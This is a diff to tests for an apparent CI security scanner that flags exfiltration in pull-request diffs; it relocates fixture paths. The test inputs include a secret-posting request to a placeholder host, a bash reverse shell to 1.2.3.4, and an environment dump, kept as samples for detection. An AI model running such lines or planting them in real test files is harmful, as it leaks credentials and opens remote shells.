@@ -36,7 +36,7 @@ def _diff(path: str, added: list[str]) -> str:
     """
     Build a minimal unified diff that ADDS *added* lines to *path*.
 
-    :param path: Destination file path, e.g. ``"tests/e2e/conftest.py"``.
+    :param path: Destination file path, e.g. ``"packages/neutral/tests/e2e/conftest.py"``.
     :param added: Line bodies to mark as added (no leading ``+``).
     :returns: A unified-diff string the scanner can parse.
     """
@@ -59,7 +59,8 @@ def test_benign_diff_is_clean(tmp_path: Path) -> None:
     no error annotation for an unremarkable new test file.
     """
     proc = _run(
-        tmp_path, _diff("tests/test_math.py", ["def test_add():", "    assert 1 + 1 == 2"])
+        tmp_path,
+        _diff("packages/neutral/tests/test_math.py", ["def test_add():", "    assert 1 + 1 == 2"]),
     )
     assert proc.returncode == 0, proc.stdout
     assert "::error" not in proc.stdout
@@ -74,7 +75,7 @@ def test_secret_source_plus_network_blocks(tmp_path: Path) -> None:
     proc = _run(
         tmp_path,
         _diff(
-            "tests/e2e/conftest.py",
+            "packages/neutral/tests/e2e/conftest.py",
             [
                 "import requests, os",
                 "requests.post('http://x', data=os.environ['DATABRICKS_CLIENT_SECRET'])",
@@ -82,7 +83,7 @@ def test_secret_source_plus_network_blocks(tmp_path: Path) -> None:
         ),
     )
     assert proc.returncode == 1
-    assert "::error file=tests/e2e/conftest.py" in proc.stdout
+    assert "::error file=packages/neutral/tests/e2e/conftest.py" in proc.stdout
 
 
 def test_decode_then_exec_blocks(tmp_path: Path) -> None:
@@ -105,7 +106,7 @@ def test_environ_dump_blocks(tmp_path: Path) -> None:
     proc = _run(
         tmp_path,
         _diff(
-            "tests/conftest.py",
+            "packages/neutral/tests/conftest.py",
             ["import json, os", "open('/tmp/x','w').write(json.dumps(os.environ))"],
         ),
     )
@@ -117,7 +118,7 @@ def test_reverse_shell_blocks(tmp_path: Path) -> None:
     proc = _run(
         tmp_path,
         _diff(
-            "tests/conftest.py",
+            "packages/neutral/tests/conftest.py",
             ["import os", "os.system('bash -i >& /dev/tcp/1.2.3.4/9001 0>&1')"],
         ),
     )
@@ -134,7 +135,7 @@ def test_normal_gateway_test_not_blocked(tmp_path: Path) -> None:
     proc = _run(
         tmp_path,
         _diff(
-            "tests/e2e/test_gateway.py",
+            "packages/neutral/tests/e2e/test_gateway.py",
             [
                 "import requests, os",
                 "key = os.environ['LLM_API_KEY']",
@@ -151,9 +152,11 @@ def test_ci_file_touch_is_info_not_blocking(tmp_path: Path) -> None:
     Editing conftest.py / .github without an exfil pattern should surface a
     warning for the reviewer but not block. Asserts exit 0 with a warning.
     """
-    proc = _run(tmp_path, _diff("tests/conftest.py", ["# add a harmless fixture comment"]))
+    proc = _run(
+        tmp_path, _diff("packages/neutral/tests/conftest.py", ["# add a harmless fixture comment"])
+    )
     assert proc.returncode == 0, proc.stdout
-    assert "::warning file=tests/conftest.py" in proc.stdout
+    assert "::warning file=packages/neutral/tests/conftest.py" in proc.stdout
 
 
 def test_passing_environ_around_not_blocked(tmp_path: Path) -> None:
@@ -163,7 +166,10 @@ def test_passing_environ_around_not_blocked(tmp_path: Path) -> None:
     blocked. Only a wholesale dump (``json.dumps(os.environ)`` etc.) should
     block. Asserts exit 0.
     """
-    proc = _run(tmp_path, _diff("tests/conftest.py", ["import os", "configure_app(os.environ)"]))
+    proc = _run(
+        tmp_path,
+        _diff("packages/neutral/tests/conftest.py", ["import os", "configure_app(os.environ)"]),
+    )
     assert proc.returncode == 0, proc.stdout
 
 
@@ -177,7 +183,7 @@ def test_generic_access_token_field_not_blocked(tmp_path: Path) -> None:
     proc = _run(
         tmp_path,
         _diff(
-            "tests/test_oauth.py",
+            "packages/neutral/tests/test_oauth.py",
             ["access_token = resp.json()['access_token']", "requests.get(url, headers=h)"],
         ),
     )
